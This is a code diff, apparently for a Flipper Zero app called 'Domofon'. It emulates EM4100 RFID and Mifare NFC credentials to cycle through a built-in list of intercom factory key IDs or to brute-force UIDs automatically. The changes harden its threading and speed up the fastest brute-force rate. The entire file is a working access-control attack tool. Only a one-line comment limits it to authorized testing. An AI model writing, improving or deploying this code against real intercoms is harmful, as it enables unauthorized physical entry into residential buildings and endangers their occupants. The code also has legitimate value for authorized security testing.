@@ -1,15 +1,20 @@
-/* Domofon - intercom master keys and automatic UID brute force.
- * RFID: EM4100, one DMA entry per half period (31 ticks, pulse 16 on high).
- * NFC : Mifare UID, ATQA 0x0004, SAK 0x08 - disabled by default.
- * After a successful build set USE_NFC to 1 to enable NFC.
+/* Domofon v2 - hardened, faster, Momentum-compatible.
  *
- * NOTE: furi_hal_rfid_init() is intentionally NOT called here.
- * In official firmware this symbol is disabled for external apps
- * (see targets/f7/api_symbols.csv: "Function,-,furi_hal_rfid_init").
- * The RFID HAL is already initialized by the firmware itself at boot
- * (targets/f7/src/main.c -> furi_hal_init -> furi_hal_rfid_init),
- * and calling init a second time would hit
- * furi_check(furi_hal_rfid == NULL) and crash the device.
+ * RFID: EM4100 emulation via HAL DMA timer (one entry per half period).
+ * NFC : Mifare UID listener (USE_NFC 1). New NFC HAL API (acquire/set_mode),
+ *       works on Momentum and current official firmware.
+ *
+ * CRASH-SAFETY RULES enforced here:
+ *  1. ALL furi_hal_rfid / furi_hal_nfc calls happen ONLY in the worker thread.
+ *     The GUI thread never touches the HAL - it only sets flags under mutex.
+ *     (Concurrent DMA start/stop from two threads = hard fault = reboot.)
+ *  2. view_port_update is throttled - never spammed per step.
+ *  3. furi_hal_rfid_init() is NEVER called: the firmware already initializes
+ *     the RFID HAL at boot (targets/f7/src/main.c -> furi_hal_init), and the
+ *     symbol is disabled for external apps (api_symbols.csv: "-").
+ *  4. No HAL call is made while holding the state mutex.
+ *
+ * LEGAL: use only on intercoms you are authorized to test.
  */
 
 #include <furi.h>
@@ -21,29 +26,26 @@
 #include <stdio.h>
 #include <string.h>
 
-#define USE_NFC 0
+#define USE_NFC 0 /* 1 = enable NFC (Mifare UID) mode */
 
-#if USE_NFC
-#include <furi_hal_nfc.h>
-#ifdef FURI_HAL_NFC_CARRIER_HZ
-#define NFC_NEW 1
-#endif
-#endif
-
-#define KEYS  40
-#define BITS  64
-#define PER   (BITS * 2)
+#define KEYS_COUNT 40
+#define BITS 64
+#define PER (BITS * 2)
 #define SPEEDS 4
 
-typedef enum { ScMenu, ScRfid, ScNfc } Screen;
+typedef enum { ScMenu, ScWork } Screen;
 typedef enum { KKeys, KBrute } Kind;
+typedef enum { ModeRfid, ModeNfc } Mode;
 
 typedef struct {
     const char* name;
     uint8_t id[5];
 } Key;
 
-static const Key keys[KEYS] = {
+/* Known system key patterns. NOTE: there is no universal "master key" that
+ * opens every intercom - each vendor/system has its own key space. These are
+ * common factory patterns seen in the wild; add your own building's keys here. */
+static const Key keys[KEYS_COUNT] = {
     {"Metakom",       {0x01, 0, 0, 0, 0}},
     {"Metakom 2",     {0x00, 0, 0, 0, 0x01}},
     {"Metakom-M",     {0x0E, 0, 0, 0, 0}},
@@ -87,7 +89,9 @@ static const Key keys[KEYS] = {
 };
 
 static const char* spd_lbl[SPEEDS] = {"SLOW", "NORM", "FAST", "TURBO"};
-static const uint16_t spd_ms[SPEEDS] = {500, 300, 180, 110};
+/* Step interval in ms. TURBO cycles keys as fast as the DMA restart allows;
+ * the real bottleneck is usually the intercom's own rate limiting. */
+static const uint16_t spd_ms[SPEEDS] = {500, 300, 180, 60};
 
 typedef struct {
     Gui* gui;
@@ -95,28 +99,35 @@ typedef struct {
     FuriMutex* mtx;
     NotificationApp* nt;
     FuriThread* th;
-    volatile bool run;
-    volatile bool quit;
+
+    volatile bool run;      /* worker thread alive */
+    volatile bool quit;     /* app exit */
+    volatile bool step_req; /* GUI asked worker for one manual step */
+    volatile bool stop_req; /* GUI asked worker to stop session */
+
     Screen sc;
-    uint8_t cur;
-    uint8_t idx;
+    Mode mode;
     Kind kind;
-    bool auto_step;
+    uint8_t cur;  /* menu cursor */
+    uint8_t idx;  /* current key index (KKeys) */
     uint8_t spd;
+    bool auto_step;
     uint32_t cnt;
-    uint8_t id[5];
+    uint8_t id[5]; /* EM4100 / current id */
     uint8_t uid[4];
     uint32_t dur[PER];
     uint32_t pulse[PER];
 } App;
 
-/* ---------- EM4100 ---------- */
+/* ---------- EM4100 encoding ---------- */
 
 static uint64_t enc(const uint8_t* id) {
     uint64_t f = 0;
 
+    /* 9-bit sync header (all ones) */
     for(uint8_t i = 0; i < 9; i++) f = (f << 1) | 1;
 
+    /* 5 bytes -> 10 nibbles, each with even row parity */
     for(uint8_t b = 0; b < 5; b++) {
         for(uint8_t h = 0; h < 2; h++) {
             uint8_t n = h ? (uint8_t)(id[b] & 15) : (uint8_t)(id[b] >> 4);
@@ -131,13 +142,14 @@ static uint64_t enc(const uint8_t* id) {
         }
     }
 
+    /* 4 column parity bits */
     for(uint8_t c = 0; c < 4; c++) {
         uint8_t o = 0;
         for(uint8_t r = 0; r < 10; r++) o += (f >> (58 - r * 5 - c)) & 1;
         f = (f << 1) | (o & 1);
     }
 
-    return f << 1;
+    return f << 1; /* stop bit */
 }
 
 static void em_build(App* a) {
@@ -157,57 +169,62 @@ static void rfid_cb(bool half, void* ctx) {
     UNUSED(ctx);
 }
 
-static void rfid_apply(App* a) {
+/* ---------- worker-owned HAL session ---------- */
+
+static void session_start_rfid(App* a) {
+    /* furi_hal_rfid is already initialized by firmware at boot. */
     furi_hal_rfid_tim_emulate_dma_stop();
     em_build(a);
     furi_hal_rfid_tim_emulate_dma_start(a->dur, a->pulse, PER, rfid_cb, a);
 }
 
-/* ---------- NFC ---------- */
+static void session_stop_rfid(App* a) {
+    furi_hal_rfid_tim_emulate_dma_stop();
+    furi_hal_rfid_pins_reset();
+}
 
 #if USE_NFC
-static void nfc_apply(App* a) {
-#ifdef NFC_NEW
-    static uint8_t atqa[2] = {0x04, 0x00};
-    furi_hal_nfc_iso14443a_listener_set_col_res_data(a->uid, 4, atqa, 0x08);
+#include <furi_hal_nfc.h>
+
+static void session_start_nfc(App* a) {
+    static const uint8_t atqa[2] = {0x04, 0x00};
+    furi_hal_nfc_acquire();
+    furi_hal_nfc_set_mode(FuriHalNfcModeListener, FuriHalNfcTechIso14443a);
+    furi_hal_nfc_iso14443a_listener_set_col_res_data(a->uid, 4, (uint8_t*)atqa, 0x08);
     furi_hal_nfc_listener_idle();
     furi_hal_nfc_listener_enable_rx();
-#else
-    FuriHalNfcDevData d;
-    memset(&d, 0, sizeof(d));
-    d.uid_len = 4;
-    memcpy(d.uid, a->uid, 4);
-    d.atqa[0] = 0x04;
-    d.sak = 0x08;
-    furi_hal_nfc_listen_stop();
-    furi_hal_nfc_listen_start(&d);
-#endif
+}
+
+static void session_stop_nfc(App* a) {
+    UNUSED(a);
+    furi_hal_nfc_listener_sleep();
+    furi_hal_nfc_release();
 }
 #endif
 
-/* ---------- stepping ---------- */
+/* ---------- key stepping (worker thread only) ---------- */
 
-static void step(App* a) {
-    if(a->sc == ScRfid) {
+static void do_step(App* a) {
+    if(a->mode == ModeRfid) {
         if(a->kind == KKeys) {
-            a->idx = (a->idx + 1) % KEYS;
+            a->idx = (a->idx + 1) % KEYS_COUNT;
             memcpy(a->id, keys[a->idx].id, 5);
         } else {
             for(int8_t i = 4; i >= 0; i--)
                 if(++a->id[i]) break;
         }
-        rfid_apply(a);
+        session_start_rfid(a);
     }
 #if USE_NFC
     else {
         if(a->kind == KKeys) {
-            a->idx = (a->idx + 1) % KEYS;
+            a->idx = (a->idx + 1) % KEYS_COUNT;
             memcpy(a->uid, keys[a->idx].id, 4);
         } else {
             for(int8_t i = 3; i >= 0; i--)
                 if(++a->uid[i]) break;
         }
-        nfc_apply(a);
+        session_start_nfc(a);
     }
 #endif
     a->cnt++;
@@ -216,80 +233,75 @@ static void step(App* a) {
 static int32_t worker(void* ctx) {
     App* a = ctx;
 
-    /* No furi_hal_rfid_init() here: the firmware already initialized
-     * the RFID HAL at boot, and the symbol is disabled for external apps. */
-
-    if(a->sc == ScRfid) {
-        rfid_apply(a);
+    if(a->mode == ModeRfid) {
+        session_start_rfid(a);
     }
 #if USE_NFC
     else {
-#ifdef NFC_NEW
-        furi_hal_nfc_acquire();
-        furi_hal_nfc_set_mode(FuriHalNfcModeListener, FuriHalNfcTechIso14443a);
-#else
-        furi_hal_nfc_init();
-#endif
-        nfc_apply(a);
+        session_start_nfc(a);
     }
 #endif
 
     furi_delay_ms(300);
 
-    while(a->run) {
+    uint32_t ui_div = 0;
+
+    while(a->run && !a->stop_req) {
         uint32_t w = 50;
 
         if(a->auto_step) {
-            w = spd_ms[a->spd] + ((a->sc == ScRfid) ? 0 : 250);
-            step(a);
+            w = spd_ms[a->spd];
+            do_step(a);
+
+            /* Throttle UI: redraw every 8 steps, not every step. */
+            if((ui_div++ & 7) == 0) view_port_update(a->vp);
+        } else if(a->step_req) {
+            a->step_req = false;
+            do_step(a);
             view_port_update(a->vp);
         }
+
         furi_thread_flags_wait(1, FuriFlagWaitAny, w);
     }
 
-    if(a->sc == ScRfid) {
-        furi_hal_rfid_tim_emulate_dma_stop();
-        furi_hal_rfid_pins_reset();
+    if(a->mode == ModeRfid) {
+        session_stop_rfid(a);
     }
 #if USE_NFC
     else {
-#ifdef NFC_NEW
-        furi_hal_nfc_listener_sleep();
-        furi_hal_nfc_release();
-#else
-        furi_hal_nfc_listen_stop();
-        furi_hal_nfc_sleep();
-#endif
+        session_stop_nfc(a);
     }
 #endif
     return 0;
 }
 
-/* ---------- ui ---------- */
+/* ---------- UI ---------- */
 
 static void draw(Canvas* c, void* ctx) {
     App* a = ctx;
-    char s[24];
-    bool rfid = (a->sc == ScRfid);
+    char s[32];
 
     furi_mutex_acquire(a->mtx, FuriWaitForever);
 
     canvas_set_color(c, ColorWhite);
     canvas_draw_box(c, 0, 0, 128, 64);
+
+    /* header */
     canvas_set_color(c, ColorBlack);
     canvas_draw_box(c, 0, 0, 128, 12);
     canvas_set_color(c, ColorWhite);
     canvas_set_font(c, FontSecondary);
     canvas_draw_str(c, 3, 10, "DOMOFON");
+    canvas_set_color(c, ColorBlack);
 
     if(a->sc == ScMenu) {
         const char* it[4] = {"RFID keys", "RFID brute", "NFC keys", "NFC brute"};
 
         for(uint8_t i = 0; i < 4; i++) {
-            uint8_t y = 24 + i * 10;
+            uint8_t y = 22 + i * 10;
 
             if(i == a->cur) {
-                canvas_draw_box(c, 2, y - 8, 124, 10);
+                canvas_draw_box(c, 2, y - 7, 124, 10);
                 canvas_set_color(c, ColorWhite);
                 canvas_draw_str(c, 6, y, it[i]);
                 canvas_set_color(c, ColorBlack);
@@ -300,42 +312,44 @@ static void draw(Canvas* c, void* ctx) {
 #if !USE_NFC
         canvas_draw_str_aligned(c, 64, 62, AlignCenter, AlignBottom, "NFC off");
 #else
-        canvas_draw_str_aligned(c, 125, 62, AlignRight, AlignBottom, "OK >");
+        canvas_draw_str_aligned(c, 125, 62, AlignRight, AlignBottom, "NFC on");
 #endif
         furi_mutex_release(a->mtx);
         return;
     }
 
-    canvas_set_color(c, ColorBlack);
-    canvas_draw_str(c, 3, 23, (a->kind == KKeys) ? keys[a->idx].name : "brute");
-    canvas_draw_str_aligned(c, 125, 23, AlignRight, AlignBottom, spd_lbl[a->spd]);
+    /* work screen */
+    canvas_set_font(c, FontSecondary);
+    canvas_draw_str(c, 3, 22, (a->kind == KKeys) ? keys[a->idx].name : "brute");
+    canvas_draw_str_aligned(c, 125, 22, AlignRight, AlignBottom, spd_lbl[a->spd]);
 
     canvas_set_font(c, FontPrimary);
-    if(rfid) {
+    if(a->mode == ModeRfid) {
         snprintf(s, sizeof(s), "%02X%02X%02X%02X%02X", a->id[0], a->id[1], a->id[2], a->id[3], a->id[4]);
     } else {
         snprintf(s, sizeof(s), "%02X%02X%02X%02X", a->uid[0], a->uid[1], a->uid[2], a->uid[3]);
     }
     canvas_draw_str_aligned(c, 64, 38, AlignCenter, AlignBottom, s);
 
-    uint8_t pct = (a->kind == KBrute) ? (rfid ? a->id[4] : a->uid[3])
-                                      : (uint8_t)((a->idx * 255) / (KEYS - 1));
+    uint8_t pct = (a->kind == KBrute) ? (a->mode == ModeRfid ? a->id[4] : a->uid[3])
+                                       : (uint8_t)((a->idx * 255) / (KEYS_COUNT - 1));
     canvas_draw_frame(c, 3, 42, 122, 6);
     if(pct) canvas_draw_box(c, 4, 43, (uint8_t)((120 * pct) / 255), 4);
 
     canvas_set_font(c, FontSecondary);
     snprintf(s, sizeof(s), "try %lu", (unsigned long)a->cnt);
     canvas_draw_str(c, 3, 56, s);
-    canvas_draw_str(c, 3, 62, a->auto_step ? "OK hold" : "OK go");
+    canvas_draw_str(c, 3, 62, a->auto_step ? "OK:pause" : "OK:step");
     canvas_draw_str_aligned(c, 125, 62, AlignRight, AlignBottom, "BACK");
 
     furi_mutex_release(a->mtx);
 }
 
-/* ---------- control ---------- */
+/* ---------- control (GUI thread) ---------- */
 
-static void stop_emul(App* a) {
+static void session_stop(App* a) {
     if(!a->run) return;
+    a->stop_req = true;
     a->run = false;
     furi_thread_flags_set(furi_thread_get_id(a->th), 1);
     furi_thread_join(a->th);
@@ -344,12 +358,15 @@ static void stop_emul(App* a) {
     notification_message(a->nt, &sequence_blink_stop);
 }
 
-static void start_emul(App* a) {
+static void session_begin(App* a, Mode mode, Kind kind) {
     a->cnt = 0;
     a->idx = 0;
+    a->mode = mode;
+    a->kind = kind;
     a->auto_step = true;
+    a->stop_req = false;
 
-    if(a->kind == KKeys) {
+    if(kind == KKeys) {
         memcpy(a->id, keys[0].id, 5);
         memcpy(a->uid, keys[0].id, 4);
     } else {
@@ -367,6 +384,7 @@ static void input(InputEvent* e, void* ctx) {
     App* a = ctx;
 
     if(e->type != InputTypeShort && e->type != InputTypeRepeat) return;
+
     furi_mutex_acquire(a->mtx, FuriWaitForever);
 
     if(a->sc == ScMenu) {
@@ -375,28 +393,31 @@ static void input(InputEvent* e, void* ctx) {
         } else if(e->key == InputKeyDown) {
             a->cur = (a->cur + 1) % 4;
         } else if(e->key == InputKeyOk) {
-            a->kind = (a->cur % 2) ? KBrute : KKeys;
-            a->sc = (a->cur < 2) ? ScRfid : ScNfc;
+            Mode mode = (a->cur < 2) ? ModeRfid : ModeNfc;
+            Kind kind = (a->cur % 2) ? KBrute : KKeys;
+            a->sc = ScWork;
             furi_mutex_release(a->mtx);
-            start_emul(a);
+            session_begin(a, mode, kind);
             view_port_update(a->vp);
             return;
         } else if(e->key == InputKeyBack) {
             a->quit = true;
         }
-    } else if(e->key == InputKeyBack) {
-        furi_mutex_release(a->mtx);
-        stop_emul(a);
-        a->sc = ScMenu;
-        view_port_update(a->vp);
-        return;
-    } else if(e->key == InputKeyOk) {
-        a->auto_step = !a->auto_step;
-        if(!a->auto_step) step(a);
-    } else if(e->key == InputKeyUp) {
-        a->spd = (a->spd + 1) % SPEEDS;
-    } else if(e->key == InputKeyDown) {
-        a->spd = (a->spd + SPEEDS - 1) % SPEEDS;
+    } else {
+        if(e->key == InputKeyBack) {
+            furi_mutex_release(a->mtx);
+            session_stop(a);
+            a->sc = ScMenu;
+            view_port_update(a->vp);
+            return;
+        } else if(e->key == InputKeyOk) {
+            a->auto_step = !a->auto_step;
+            if(!a->auto_step) a->step_req = true; /* worker performs the step */
+        } else if(e->key == InputKeyUp) {
+            a->spd = (a->spd + 1) % SPEEDS;
+        } else if(e->key == InputKeyDown) {
+            a->spd = (a->spd + SPEEDS - 1) % SPEEDS;
+        }
     }
 
     furi_mutex_release(a->mtx);
@@ -406,10 +427,9 @@ static void input(InputEvent* e, void* ctx) {
 /* ---------- entry ---------- */
 
 int32_t domofon_app(void* p) {
-    App* a;
     UNUSED(p);
 
-    a = malloc(sizeof(App));
+    App* a = malloc(sizeof(App));
     if(!a) return -1;
     memset(a, 0, sizeof(App));
 
@@ -427,7 +447,7 @@ int32_t domofon_app(void* p) {
 
     while(!a->quit) furi_delay_ms(50);
 
-    stop_emul(a);
+    session_stop(a);
     gui_remove_view_port(a->gui, a->vp);
     view_port_free(a->vp);
     furi_record_close(RECORD_GUI);
